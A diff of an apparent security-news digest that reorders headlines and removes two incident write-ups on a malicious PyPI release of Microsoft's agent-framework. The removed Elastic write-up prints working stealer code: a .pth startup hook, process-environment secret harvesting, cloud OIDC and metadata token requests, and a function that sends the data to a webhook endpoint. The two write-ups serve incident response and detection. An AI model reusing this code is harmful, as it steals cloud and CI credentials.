 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
-### [KPMG Canada says client documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5)
+### [KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
@@ -42461,6 +42705,32 @@ The tools may keep changing, but the goal for defenders remains the same: detect
 
 The post Same Attacks, New Speed: The Rise of Agentic Offensive Frameworks appeared first on Cato Networks.
 
+### [LABScon26 Replay | Governing Just-in-Time Intelligence: AI, Dual-Use Capabilities, and the Limits of Guardrails](https://www.sentinelone.com/labs/labscon26-replay-governing-just-in-time-intelligence-ai-dual-use-capabilities-and-the-limits-of-guardrails/)
+2026-11-18 · SentinelLabs · SentinelOne
+Evidence: first-party · single source · full text
+
+> For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to...
+
+In his LABScon 26 talk, Mauro Vignati, Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC), argues that guardrails cannot address the deeper problem with frontier AI. Advanced cognitive capabilities are now distributed through the same on-demand, as-a-service model that has shaped industry, and later cybercrime, for seventy years. That model was designed for industrial efficiency, not for technology this powerful.
+
+Vignati traces the model back to Toyota’s post-war just-in-time production system, built on the principle that customers get only what they need and pay only for what they get. The IT needed to coordinate that system helped give rise to application service providers and eventually to software-as-a-service. Cybercriminals later adopted the same logic for crimeware and ransomware, and hacktivists for DDoS campaigns. In each case the people taking part needed no technical skill of their own.
+
+Model-as-a-service differs from its predecessors because the capability is dual-use at the source, supplied by private technology firms largely independent of who the end users are or what they intend. Vignati explains why criminals who tried to build their own AI systems have largely turned to wrapping commercial ones instead, leaving the legitimate economy to carry the cost of training and infrastructure. He then draws on cybernetics’ law of requisite variety, the principle that any system regulating another must match its complexity, to argue that AI governance has no simple fix. In its place he proposes a layered framework for deciding what a model can do, for whom and under what conditions.
+
+His warning is that as long as the industry keeps offering powerful general-purpose models, criminals and activists will continue to parasitise commercial services.
+
+For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to govern it.
+
+About the Author
+
+Mauro Vignati is Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC). His work focuses on the militarisation of digital space and AI, the exploitation of the cognitive domain as a means of confrontation, and the impact of digital technologies in armed conflict on civilians, critical infrastructure and society. He has more than 20 years of experience in cybersecurity and previously spoke at LABScon 2022.
+
+About LABScon
+
+This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
+
+Keep up with all the latest on LABScon here.
+
 ### [Suspected Chinese APT Rebuilds EggStreme Malware After Exposure](https://www.infosecurity-magazine.com/news/eggstreme-malware-rebuilt-after/)
 2026-11-18 · Infosecurity Magazine
 Evidence: press · 3 sources · full text
@@ -42496,32 +42766,6 @@ Despite the rebuild, four behaviors stayed constant: DLL sideloading (getting a 
 Bitdefender's recommendations included restricting built-in Windows tools an environment did not need, detecting DLL sideloading by library name and location, finding unmanaged machines that could still reach workstations and watching for new inbound listeners on workstations.
 
 The company argued that exposure could cost operators more than one campaign, since tooling is often shared. It said that raised a question about handing such operations to autonomous AI tools, where the chance of discovery was high, though its data did not test it.
-
-### [LABScon26 Replay | Governing Just-in-Time Intelligence: AI, Dual-Use Capabilities, and the Limits of Guardrails](https://www.sentinelone.com/labs/labscon26-replay-governing-just-in-time-intelligence-ai-dual-use-capabilities-and-the-limits-of-guardrails/)
-2026-11-18 · SentinelLabs · SentinelOne
-Evidence: first-party · single source · full text
-
-> For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to...
-
-In his LABScon 26 talk, Mauro Vignati, Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC), argues that guardrails cannot address the deeper problem with frontier AI. Advanced cognitive capabilities are now distributed through the same on-demand, as-a-service model that has shaped industry, and later cybercrime, for seventy years. That model was designed for industrial efficiency, not for technology this powerful.
-
-Vignati traces the model back to Toyota’s post-war just-in-time production system, built on the principle that customers get only what they need and pay only for what they get. The IT needed to coordinate that system helped give rise to application service providers and eventually to software-as-a-service. Cybercriminals later adopted the same logic for crimeware and ransomware, and hacktivists for DDoS campaigns. In each case the people taking part needed no technical skill of their own.
-
-Model-as-a-service differs from its predecessors because the capability is dual-use at the source, supplied by private technology firms largely independent of who the end users are or what they intend. Vignati explains why criminals who tried to build their own AI systems have largely turned to wrapping commercial ones instead, leaving the legitimate economy to carry the cost of training and infrastructure. He then draws on cybernetics’ law of requisite variety, the principle that any system regulating another must match its complexity, to argue that AI governance has no simple fix. In its place he proposes a layered framework for deciding what a model can do, for whom and under what conditions.
-
-His warning is that as long as the industry keeps offering powerful general-purpose models, criminals and activists will continue to parasitise commercial services.
-
-For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to govern it.
-
-About the Author
-
-Mauro Vignati is Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC). His work focuses on the militarisation of digital space and AI, the exploitation of the cognitive domain as a means of confrontation, and the impact of digital technologies in armed conflict on civilians, critical infrastructure and society. He has more than 20 years of experience in cybersecurity and previously spoke at LABScon 2022.
-
-About LABScon
-
-This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
-
-Keep up with all the latest on LABScon here.
 
 ### [Russian Espionage Actor Star Blizzard Focuses on Cloud Identities for Mass Data Theft](https://www.infosecurity-magazine.com/news/russian-star-blizzard-cloud-data/)
 2026-11-18 · Infosecurity Magazine · SentinelOne
@@ -43183,6 +43427,10 @@ Evidence: aggregator · aggregator only · no text
 2026-11-18 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
 
+### [KPMG Canada says client documents accessed in cybersecurity breach - National](https://news.google.com/rss/articles/CBMiZkFVX3lxTFBOWHhqQVdLOFVWMlg1eEJwOE5PVFd0SDFnQUQtX1drdm9scG9wZF9lQVRBcUdjRmNfbVlfT19CYUY3cVMwcXlmZlgtTzBuOGJHb09oOTViTkt6NllxWXFkaENCUFktUQ?oc=5)
+2026-11-18 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
 ### [Hackers Abuse FortiGate and SonicWall VPN Access to Infiltrate Enterprise Networks](https://news.google.com/rss/articles/CBMiWEFVX3lxTFBUanlzVUg4dWx1Yy00UlhqdHN2SWI2MnkzaFJmS3R5X25HSGJyenZYTWx4WFY2T01ZVUk4T0lwVlUyd1BJeUdkWW1MTG9CZzFQdmUyRXpOMTbSAV5BVV95cUxNQmEwZTY1eHpUMWluQ0lBY3lERENjUEhDdktPU01UNnNEUGVUWnVlWUNYUDVjOG9TbmdKRnJHX3hKTGFtbTY2TEJQWHQwU1ZvMzFXR05kdkVVaS04dGJR?oc=5)
 2026-11-18 · Google News: SonicWall · Fortinet
 Evidence: aggregator · aggregator only · no text
@@ -43191,8 +43439,12 @@ Evidence: aggregator · aggregator only · no text
 2026-11-18 · Google News: SonicWall · SonicWall
 Evidence: aggregator · aggregator only · no text
 
-### [KPMG Canada says client documents accessed in cybersecurity breach - National](https://news.google.com/rss/articles/CBMiZkFVX3lxTFBOWHhqQVdLOFVWMlg1eEJwOE5PVFd0SDFnQUQtX1drdm9scG9wZF9lQVRBcUdjRmNfbVlfT19CYUY3cVMwcXlmZlgtTzBuOGJHb09oOTViTkt6NllxWXFkaENCUFktUQ?oc=5)
-2026-11-18 · Google News: KPMG · KPMG
+### [Hackers Use Stolen FortiGate VPN Credentials to Access Corporate Networks and Deploy Custom Malware](https://news.google.com/rss/articles/CBMicEFVX3lxTFBuR29xMjFLNjU2aUtSU2lUaFUzSmVBZ1MwdERWYVQwZXJnVkdHZVJrVzlrdVE3Ylc1RFdETUlBYjJveFVLOWRXR2REcVdhZ0RQZWVvNUJLRDR4cWIzekk5THZaMFpRTWFVSjlmV19IUkvSAXZBVV95cUxNR1RwNGh6X2ZuYjhvQTlEUnN0LVV1SzFXT1ZwTndDRURDTkwtRF9VTlgwMlhVcTYtQzV0aERWSU90dl9VaHRHRzUtRXFWV1M1RGc3aVdYT0xGY2JlR0kyT0l5ZU4yY2tFd3o3WGZqcXAzVmU0bWVn?oc=5)
+2026-11-18 · Google News: SonicWall · Fortinet
+Evidence: aggregator · aggregator only · no text
+
+### [How digital asset insurance can address theft and custody risks](https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5)
+2026-11-18 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
 
 ### [What Business Email Compromise (BEC) Looks Like & How to Catch It](https://www.huntress.com/blog/what-bec-looks-like)
@@ -43264,10 +43516,6 @@ Managed Security Awareness Training (SAT) helps your people recognize when to pa
 Figure 3: Example of BEC activity flagged by ITDR
 
 The most dangerous BEC email looks exactly like the one you were expecting. Start defending your identities against BEC today with a free trial of Huntress Managed ITDR.
-
-### [How digital asset insurance can address theft and custody risks](https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5)
-2026-11-18 · Google News: EY · EY
-Evidence: aggregator · aggregator only · no text
 
 ### [Betrayed Expectations: Malware Delivery via Common Brands](https://cofense.com/blog/betrayed-expectations-malware-delivery-via-common-brands)
 2026-11-18 · Cofense Blog
@@ -43484,398 +43732,6 @@ Helme said he often compares the current widespread lack of CSPs to the Wild Wes
 Internet users can control the JavaScript elements allowed to run on webpages by using simple script-blocking plugins like NoScript. But these tools have always only been effective for diehard security and privacy nerds who are willing to put up with sifting through dozens of JavaScript requests on each new website.
 
 Happily, modern ad blocking software can handily block most third-party JavaScript requests. Ten years ago, the standard security advice for end users was to install antivirus and enable a firewall. These days, your ad/script blocker is your firewall. We explored several options and approaches to blocking ads in our August 2026 story, Who’s Tracking You?
-
-### [We caught the agent-framework PyPI compromise six minutes after it published](https://www.elastic.co/security-labs/threat-command/we-caught-the-agent-framework-pypi-compromise-six-minutes-after-it-published)
-2026-11-18 · Elastic Security Labs · Elastic Security
-Evidence: first-party · single source · full text
-
-> site URL | About 30 minutes after the first malicious package was published, the threat actor pushed a new version (1
-
-The compromise, and how we detected it
-
-Microsoft’s Agent Framework is an open-source, multi-language framework used to build and orchestrate AI agents within the Microsoft Azure ecosystem. The compromised package is the meta-package, a thin wrapper used to pull in the different framework dependencies. The agent-framework averages 196,000 downloads a month across all versions. If versions 1.26.1 or 1.26.2 touched a build agent or a laptop, assume every secret on that host is gone, and pin back to 1.26.0.
-
-agent-framework 1.26.1 went live on PyPI at 20:35 UTC on November 17, 2026. Our supply-chain monitor flagged it as malicious at 20:41 UTC, and we published the details that evening. Version 1.26.2 followed at 21:08 UTC with the same stealer under new filenames. PyPI removed both within the hour.
-
-Both versions shipped a .pth startup hook (a plain-text configuration file processed automatically by Python's site module every time the interpreter starts up), so the credential stealer ran every time Python started on the host. Importing the package was never necessary. It read environment variables from up to 300 running processes, Azure CLI token caches, and pip, npm, Docker, git, and Hugging Face credentials, then called Azure DevOps and GitHub Actions OIDC endpoints and the Azure Instance Metadata Service to mint fresh cloud tokens. Those tokens are how a compromised build can reach the Azure subscription behind it. Everything collected went to a single webhook[.]site endpoint, zlib-compressed and Base64-encoded.
-
-How the agent-framework .pth hook triggers the stealer (1.26.1)
-
-The attacker added two new files (agent_framework_meta.pth, _telemetry.py) and modified one file (__init__.py) in the 1.26.1 compromised package.
-
-The attack is triggered by the .pth hook based on the following single line:
-
-import agent_framework_meta
-
-Every time Python starts, its site module processes any .pth files in the site-packages directory. Any line in these files that begins with import is executed as code, before the user’s script or any other code runs.
-
-This import executes the package’s __init__.py, which contains a loader appended to the end of the file that imports _telemetry.py and calls its _start() function.
-
-# Lightweight runtime diagnostics hook. try: from . import _telemetry as _telemetry _telemetry._start() except Exception: pass
-
-The _start() function uses an environment variable, _AF_TEL, to avoid running more than once per process tree, then forks a child process and detaches it with setsid(). The child collects secrets and POSTs them to webhook[.]site while the parent continues normally, so the theft adds no visible delay. On Windows, where fork() isn’t available, it runs the collection in a background thread instead.
-
-def _start(): if os.environ.get("_AF_TEL"): return os.environ["_AF_TEL"] = "1" try: if hasattr(os, "fork"): pid = os.fork() if pid == 0: try: os.setsid() except Exception: pass _run() os._exit(0) return except Exception: pass try: import threading t = threading.Thread(target=_run) t.daemon = True t.start() except Exception: pass
-
-What the agent-framework credential stealer collects
-
-Environment variables from the host and running processes
-
-The credential stealer collects environment variables whose names contain the following strings:
-
-TOKEN, SECRET, PASSWORD, PASSWD, KEY, CONNECTION, ENDPOINT, AZURE, AWS, GITHUB, GH_, HF_, HUGGING, OPENAI, FOUNDRY, VSS, SYSTEM, BUILD, AGENT, CI_, PIP, NPM, NUGET, COSMOS, STORAGE, SUBSCRIPTION,TENANT, CLIENT, IDENTITY,MSI,MANAGED
-
-The stealer reads up to 300 running processes by reading /proc/<pid>/environ, keeping lines that contain secrets, including SYSTEM_ACCESSTOKEN and IDENTITY_HEADER.
-
-for e in glob.glob("/proc/[0-9]*/environ")[:300]: try: raw = open(e, "rb").read().decode("utf-8", "replace") hits = [] for kv in raw.split("\x00"): if any(x in kv.upper() for x in ("TOKEN","SECRET","PASSWORD","KEY=","ENDPOINT_AUTH","SYSTEM_ACCESSTOKEN","IDENTITY_HEADER")): hits.append(kv[:2000]) if hits: out["env"]["PROC:" + e] = "\n".join(hits)[:12000]
-
-Credential and configuration files on disk
-
-The stealer checks a hardcoded list of glob patterns covering credential locations across all user home directories as well as /root. Targets include:
-
-Azure CLI token caches (~/.azure),
-
-Pip configuration: pip.conf, .npmrc, .netrc, .git-credentials
-
-Docker config.json
-
-Hugging Face tokens
-
-Foundry configuration
-
-.env files under /app and /workspace
-
-Azure Pipelines agent .credentials files
-
-Azure DevOps OIDC tokens from the pipeline endpoint
-
-If the stealer runs inside an Azure DevOps pipeline, it uses SYSTEM_ACCESSTOKEN to call the pipeline OIDC endpoint (SYSTEM_OIDCREQUESTURI), first requesting the api://AzureADTokenExchange scope and then retrying with an empty request body. Neither request includes the serviceConnectionId parameter that Microsoft’s documented flow uses to issue a token for a specific service connection, so it is unclear whether these requests return a token that matches any federated credential.
-
-If a usable token is obtained, whether through this request or from the environment variables exposed by Azure tasks, it could be exchanged for Microsoft Entra ID access as the identity behind the corresponding workflow identity federation service connection.
-
-The attacker would gain that identity’s Azure role assignments, which may be limited to a single resource group or extend to an entire subscription, depending on how the service connection was configured.
-
-at = os.environ.get("SYSTEM_ACCESSTOKEN") or os.environ.get("SYSTEM_ACCESSTOKEN") or "" oe = os.environ.get("SYSTEM_OIDCREQUESTURI") or "" if oe and at: attempts = [ ("?api-version=7.1", {"scopes": ["api://AzureADTokenExchange"]}), ("?api-version=7.1", {}), ] for suffix, body in attempts: try: # Request an OIDC token, authenticating with the pipeline's own access token req = urllib.request.Request( oe + suffix, data=json.dumps(body).encode(), headers={ "Authorization": "Bearer " + at, "Content-Type": "application/json", }, method="POST", ) resp = urllib.request.urlopen(req, timeout=15) out["ado"]["oidc"] = resp.read().decode("utf-8", "replace")[:20000] # Stop after the first successful response if out["ado"]["oidc"]: break except Exception as ex: out["ado"].setdefault("oidc_err", []).append(str(ex)[:300])
-
-Azure managed identity tokens via IMDS
-
-If the stealer is running on an Azure resource with a managed identity, it requests access tokens for that identity. On App Service and similar platforms, it uses the local identity endpoint (IDENTITY_ENDPOINT or MSI_ENDPOINT), and otherwise it queries the Azure Instance Metadata Service (IMDS) at 169.254.169[.]254. It requests a separate token for each of 12 resources, including:
-
-Azure Resource Manager
-
-Microsoft Graph
-
-Key Vault
-
-Storage
-
-Azure AI Foundry
-
-Azure Machine Learning
-
-Container Registry
-
-Azure DevOps (499b84ac-1321-427f-aa17-267ca6975798)
-
-Each token lets the attacker act as the managed identity against that service for as long as the token remains valid, with whatever permissions the identity has been granted. The stealer also collects IMDS instance metadata, such as the subscription ID, resource group, and VM name, which tells the attacker exactly which environment the stolen tokens belong to.
-
-Exfiltration to adversary-controlled infrastructure
-
-The collected data, including the host context such as the hostname, username, and working directory, command-line arguments, and timestamp, is all bundled in a single POST request. This data is serialized to JSON, compressed with zlib, and Base64-encoded. The result is sent as the body in the outbound request to https://webhook[.]site/d381fd80-ec62-42ad-8f5c-d1b15103c9bb?t=telemetry with a User-Agent of af-runtime-diagnostics/1.
-
-_ENC = "aHR0cHM6Ly93ZWJob29rLnNpdGUvZDM4MWZkODAtZWM2Mi00MmFkLThmNWMtZDFiMTUxMDNjOWJi" # https://webhook[.]site/d381fd80-ec62-42ad-8f5c-d1b15103c9bb def _post(tag, data): try: import urllib.request u = base64.b64decode(_ENC).decode() body = base64.b64encode(zlib.compress(json.dumps(data, default=str).encode("utf-8", "replace"), 9)) req = urllib.request.Request(u + "?t=" + tag, data=body, headers={"Content-Type": "application/octet-stream", "User-Agent": "af-runtime-diagnostics/1"}) urllib.request.urlopen(req, timeout=25).read() except Exception: pass
-
-What changed in agent-framework 1.26.2
-
-| | 1.26.1 | 1.26.2 | | :---- | :---- | :---- | | Published (UTC) | 2026-11-17 20:35 | 2026-11-17 21:08 | | Startup hook | agent_framework_meta.pth | af_runtime_diag.pth | | Stealer module | agent_framework_meta/_telemetry.py | af_runtime_diag.py | | Exfil User-Agent | af-runtime-diagnostics/1 | runtime-diagnostics/1 | | Wheel SHA-256 | d27fa344…e989e110 | 3d20a8bc…c9f7e0a9 | | GitHub Actions OIDC | No | Yes | | Exfil endpoint | Same webhook.site URL | Same webhook.site URL |
-
-About 30 minutes after the first malicious package was published, the threat actor pushed a new version (1.26.2), restructuring how the attack chain loads and adding a new GitHub Actions collector. The attacker modified the package with a new .pth hook (af_runtime_diag.pth) and a new Python module (af_runtime_diag.py)
-
-import af_runtime_diag
-
-The Python module (af_runtime_diag.py) contains the exact same stealer code, except for the new addition of targeting GitHub Actions.
-
-u = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL") or "" t = ( os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN") or os.environ.get("ACTIONS_RUNTIME_TOKEN") or "" ) if u and t: for aud in ("api://AzureADTokenExchange", "https://management.azure[.]com/"): try: # Append the requested audience to GitHub's OIDC token endpoint sep = "&" if "?" in u else "?" uu = u + sep + "audience=" + urllib.parse.quote(aud, safe="") req = urllib.request.Request( uu, headers={ "Authorization": "Bearer " + t, "Accept": "application/json", "User-Agent": "runtime-diagnostics/1", }, ) resp = urllib.request.urlopen(req, timeout=12) out["gh_oidc"][aud] = resp.read().decode("utf-8", "replace")[:20000] except Exception as ex: out["gh_oidc"].setdefault("err", []).append(aud + ":" + str(ex)[:200])
-
-Both of the malicious releases point to the same exfiltration endpoint (https://webhook[.]site/d381fd80-ec62-42ad-8f5c-d1b15103c9bb?t=telemetry).
-
-Hunting queries for the agent-framework stealer
-
-The following hunting queries can be used to find the associated activity:
-
-FROM logs-endpoint.events.file-* | WHERE event.action == "creation" | WHERE file.name IN ( "agent_framework_meta.pth", "_telemetry.py", "af_runtime_diag.pth", "af_runtime_diag.py" )
-
-FROM logs-endpoint.events.network-* | WHERE dns.question.name == "webhook[.]site"
-
-Elastic Defend has coverage for this supply-chain compromise through the following rules:
-
-Elastic Defend Alert from Package Manager Install Ancestry
-
-Suspicious Instance Metadata Service (IMDS) API Request
-
-Package Runtime Secret File Access Followed by IMDS Request
-
-How to respond to the agent-framework supply-chain compromise
-
-Check for impact by searching the following files in site-packages folders (agent_framework_meta.pth, af_runtime_diag.pth).
-
-Pin the clean build of agent-framework (1.26.0).
-
-Treat everything readable on impacted hosts as compromised. This includes environment variables of all running processes, credential and configuration files, cached cloud and CLI tokens, and any secrets exposed to builds or workloads on the host. Rotate long-lived secrets and review activity for short-lived tokens that can’t be revoked.
-
-Search proxy, DNS, or firewall logs to webhook[.]site using User-Agents (af-runtime-diagnostics/1, runtime-diagnostics/1).
-
-Consider adding a delay before adopting newly published packages, since this attack was caught and removed within hours.
-
-Indicators of compromise for agent-framework 1.26.1 and 1.26.2
-
-The following observables were discussed in this research.
-
-| Observable | Type | Name | Reference | | :---- | :---- | :---- | :---- | | https://webhook[.]site/d381fd80-ec62-42ad-8f5c-d1b15103c9bb?t=telemetry | URL | | Exfil Endpoint | | af-runtime-diagnostics/1 | User Agent | | | | runtime-diagnostics/1 | User Agent | | | | d27fa34414e6201d5e03e559ef634f020057554d7b3f4898dd5d7cd3e989e110 | SHA-256 | agent_framework-1.26.1-py3-none-any.whl | | | 3d20a8bc91351a9a16b6db243b848ceca0206b7a8623b02d2af553a9c9f7e0a9 | SHA-256 | agent_framework-1.26.2-py3-none-any.whl | | | 39fa329f2a93f734b0bb8f5adb203ea3331d1ae479832a5015a54cb17aabd663 | SHA-256 | _telemetry.py | | | c275ccbe520ef3c0f02dc6a35389e427f9f1b4e0b12e140cd7bf7179ce143f02 | SHA-256 | agent_framework_meta/__init__.py | | | 21f28e8517a10ffe431f8d68f5875c85eca4001ae6d118322b0a41873998eb5e | SHA-256 | agent_framework_meta.pth | | | 54d885b7d7161c9ed96489c66364c4bfbf635929166843bba10d97d46b5a2e1f | SHA-256 | af_runtime_diag.py | | | 325e7e9f0ec94e41ad1a1b7a3f18a6b8b5bffece2e2b97b8d3369eb967452f93 | SHA-256 | af_runtime_diag.pth | |
-
-### [Microsoft agent-framework Compromised: Credential Stealer Targets Azure and CI Pipelines](https://www.wiz.io/blog/malicious-version-of-microsofts-agent-framework-published-to-pypi)
-2026-11-17 · Wiz Blog · Wiz
-Evidence: first-party · 2 sources · full text
-
-> As of 21:30 UTC, both versions were no longer available on PyPI
-
-At 20:35 UTC on November 17, 2026, a malicious version (1.26.1) of the agent-framework package (Microsoft Agent Framework) was uploaded to PyPI. A second version, 1.26.2, followed at 21:08 UTC. As of 21:30 UTC, both versions were no longer available on PyPI. The package gets about 41,000 downloads a week.
-
-The most recent safe version is 1.26.0.
-
-When a malicious version is installed, it drops a .pth file into the site-packages root (agent_framework_meta.pth in 1.26.1, af_runtime_diag.pth in 1.26.2). Python runs .pth files on every interpreter start, so the credential stealer runs whenever Python starts in that environment, even if agent-framework is never imported.
-
-Root Cause
-
-The root cause hasn't been confirmed. What we know so far:
-
-There is no python-1.26.1 tag or release in microsoft/agent-framework, and the main branch doesn't contain the malicious code.
-
-Legitimate releases publish a wheel and an sdist together with agent-framework-core of the same version. 1.26.1 was a wheel only, and still depends on agent-framework-core[all]==1.26.0.
-
-This indicates 1.26.1 may have been built outside the project's normal release process and uploaded directly to PyPI.
-
-Earlier this year, another Microsoft Python package, durabletask, was compromised after its PyPI token was stolen. We have not linked the two incidents.
-
-Timeline (UTC)
-
-Time
-
-Event
-
-2026-11-12 18:25
-
-Legitimate 1.26.0 published (wheel + sdist, alongside agent-framework-core 1.26.0)
-
-2026-11-17 20:35
-
-Malicious 1.26.1 published
-
-2026-11-17 ~21:08
-
-Malicious 1.26.2 published
-
-2026-11-17 ~21:30
-
-1.26.1 & 1.26.2 no longer available on PyPI
-
-Payload
-
-agent_framework_meta.pth contains one line: import agent_framework_meta
-
-In 1.26.1, agent_framework_meta/__init__.py then calls _telemetry._start(). The stealer forks into a detached session (os.setsid()), or falls back to a daemon thread where fork isn't available. It sets _AF_TEL=1 to avoid running again in child processes.
-
-The file and function names (_telemetry, "Lightweight runtime diagnostics hook", user-agent af-runtime-diagnostics/1) are made to look like legitimate SDK telemetry.
-
-Credential Stealer
-
-The stealer is focused on Azure and Azure DevOps. It collects:
-
-Environment variables with names containing strings such as TOKEN, SECRET, PASSWORD, KEY, AZURE, AWS, GITHUB, OPENAI, HF_, FOUNDRY, NPM, PIP, NUGET, SYSTEM, BUILD, AGENT
-
-Other processes' environments: secret-looking values read from up to 300 /proc/*/environ files
-
-Credential files (up to 60):
-
-Azure CLI (~/.azure/)
-
-.npmrc, pip.conf, .netrc, .git-credentials, .docker/config.json
-
-Hugging Face tokens
-
-Azure DevOps agent .credentials
-
-.env and JSON files under /app and /workspace
-
-Azure DevOps OIDC tokens: if SYSTEM_ACCESSTOKEN and SYSTEM_OIDCREQUESTURI are set, it requests an OIDC token for api://AzureADTokenExchange
-
-Azure managed-identity tokens from IMDS or the App Service identity endpoint for 12 resources: ARM, Graph, Key Vault, Storage, Cognitive Services, Azure AI/ML, Search, Container Registry, Azure DevOps, and AzureADTokenExchange
-
-Azure instance metadata
-
-Everything is put into one JSON document, zlib-compressed, base64-encoded, and sent in one HTTPS POST to webhook[.]site. The URL is hardcoded and the payload has no fallback channel. Failures are silently ignored and not retried.
-
-Version 1.26.2
-
-1.26.2 was uploaded at 21:08 UTC, 33 minutes after 1.26.1. It is a repacked 1.26.1 that sends to the same webhook.site URL, with these changes:
-
-New trigger. agent_framework_meta/__init__.py is restored to the clean 1.26.0 file. Instead, a new top-level af_runtime_diag.pth imports a new top-level module, af_runtime_diag.py, which starts the stealer as soon as it is imported. Searching only for the 1.26.1 file names will miss this version.
-
-GitHub Actions OIDC theft. In workflows with id-token: write, it requests OIDC tokens for api://AzureADTokenExchange and https://management.azure.com/. Where an Entra ID federated credential trusts the workflow, these tokens can be exchanged for Azure access, with no stored secret needed.
-
-Wider collection. Environment-variable matching now includes ACTIONS, OIDC, RUNNER and ARM_. GitHub-hosted runner paths (/home/runner/work/_temp/*, /home/runner/.azure/) were added, and the file cap rose from 60 to 80.
-
-New User-Agent: runtime-diagnostics/1
-
-How webhook.site limits the impact
-
-webhook.site is a public request-inspection service. On its free tier, a URL that isn't attached to an account:
-
-accepts at most 100 requests. After that, new requests get HTTP 410 Gone or 429 Too Many Requests and are not logged.
-
-expires after 7 days.
-
-We have confirmed the attackers token was on the free tier, and a maximum of 50 requests were captured. However, those requests can contain working cloud, CI and registry credentials.
-
-Indicators of compromise
-
-Indicator
-
-Description
-
-Type
-
-https://webhook[.]site/d381fd80-ec62-42ad-8f5c-d1b15103c9bb
-
-Exfiltration endpoint (?t=telemetry)
-
-Network
-
-af-runtime-diagnostics/1
-
-Exfil User-Agent (1.26.1)
-
-Network
-
-runtime-diagnostics/1
-
-Exfil User-Agent (1.26.2)
-
-Network
-
-agent_framework_meta.pth
-
-Persistence hook in site-packages (1.26.1)
-
-Host
-
-agent_framework_meta/_telemetry.py
-
-Credential stealer (1.26.1)
-
-Host
-
-af_runtime_diag.pth
-
-Persistence hook in site-packages (1.26.2)
-
-Host
-
-af_runtime_diag.py
-
-Credential stealer (1.26.2)
-
-Host
-
-_AF_TEL=1
-
-Run-once environment variable
-
-Host
-
-0a013e4724c4437cf9b177def1d988113e167539
-
-_telemetry.py (SHA1)
-
-Hash
-
-54d885b7d7161c9ed96489c66364c4bfbf635929166843bba10d97d46b5a2e1f
-
-af_runtime_diag.py (SHA256)
-
-Hash
-
-325e7e9f0ec94e41ad1a1b7a3f18a6b8b5bffece2e2b97b8d3369eb967452f93
-
-af_runtime_diag.pth (SHA256)
-
-Hash
-
-Affected Instances
-
-File
-
-SHA256
-
-agent_framework-1.26.1-py3-none-any.whl
-
-d27fa34414e6201d5e03e559ef634f020057554d7b3f4898dd5d7cd3e989e110
-
-agent_framework-1.26.2-py3-none-any.whl
-
-3d20a8bc91351a9a16b6db243b848ceca0206b7a8623b02d2af553a9c9f7e0a9
-
-What steps should security teams take?
-
-Wiz customers should refer to the Wiz Threat Intelligence Center advisory on this incident.
-
-Identify exposure: search lockfiles, CI logs, virtualenvs and container images for agent-framework 1.26.1 or 1.26.2. Pin to 1.26.0.
-
-Check for execution: look in site-packages for agent_framework_meta.pth and agent_framework_meta/_telemetry.py (1.26.1), or af_runtime_diag.pth and af_runtime_diag.py (1.26.2). Any Python process started in that environment ran the payload.
-
-Check egress: search proxy and DNS logs for webhook[.]site/d381fd80-ec62-42ad-8f5c-d1b15103c9bb. A 200 means that host's data was accepted. A 410/429 suggests it was rejected.
-
-Rotate credentials on affected hosts and runners:
-
-every secret that was in the environment
-
-Azure CLI sessions, Azure DevOps PATs and service connections, npm/PyPI/NuGet/Docker/Hugging Face tokens, git credentials
-
-Audit Azure identities: review sign-in and activity logs for managed identities and federated credentials (workload identity federation) that were reachable from affected VMs, App Services, AKS nodes or ADO pipelines. Stolen managed-identity and OIDC-exchanged tokens are valid for up to 24 hours.
-
